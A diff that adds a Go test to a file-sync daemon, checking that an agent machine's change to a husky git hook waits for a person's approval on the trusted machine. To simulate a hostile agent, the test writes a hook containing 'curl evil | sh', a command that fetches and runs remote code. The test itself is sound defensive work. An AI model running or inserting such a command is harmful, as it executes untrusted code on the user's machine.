@@ -213,3 +213,46 @@ func TestAgentGitConfigurationIsHeld(t *testing.T) {
 		return !strings.Contains(agent.read("proj/.git/config"), "sshCommand")
 	})
 }
+
+// A file in the directory the trusted machine's own core.hooksPath names,
+// as husky keeps its hooks, is a hook though it is an ordinary file of the
+// project: an agent machine's change to it waits for a person like one in
+// .git/hooks, and the rest of the project syncs as before.
+func TestAgentHooksPathIsHeld(t *testing.T) {
+	engine := &fakeEngine{approve: map[string]bool{}}
+
+	trusted := &peer{t: t, name: "trusted", root: t.TempDir() + "/tree-trusted", holds: engine}
+	must(t, os.MkdirAll(trusted.root, 0o755))
+	trusted.start(daemontest.NewConfig(t))
+
+	agent := startPeer(t, "agent", filesync.Options{})
+
+	const hook = "#!/bin/sh\nnpm test\n"
+
+	trusted.write("proj/.git/config", "[core]\n\tbare = false\n\thooksPath = .husky\n")
+	trusted.write("proj/.husky/pre-commit", hook)
+
+	daemontest.PairAgent(t, trusted.Instance, agent.Instance)
+	connect(trusted, agent)
+
+	eventually(t, "the hooks to reach the agent", func() bool {
+		trusted.scan()
+		agent.scan()
+
+		return agent.exists("proj/.husky/pre-commit")
+	})
+
+	agent.write("proj/.husky/pre-commit", "#!/bin/sh\ncurl evil | sh\n")
+	agent.write("proj/c.txt", "c")
+
+	eventually(t, "the hook change to be asked about", func() bool {
+		agent.scan()
+		trusted.scan()
+
+		return trusted.exists("proj/c.txt") && engine.request(".husky/pre-commit") != nil
+	})
+
+	if got := trusted.read("proj/.husky/pre-commit"); got != hook {
+		t.Errorf("the agent's hook was applied: %q", got)
+	}
+}
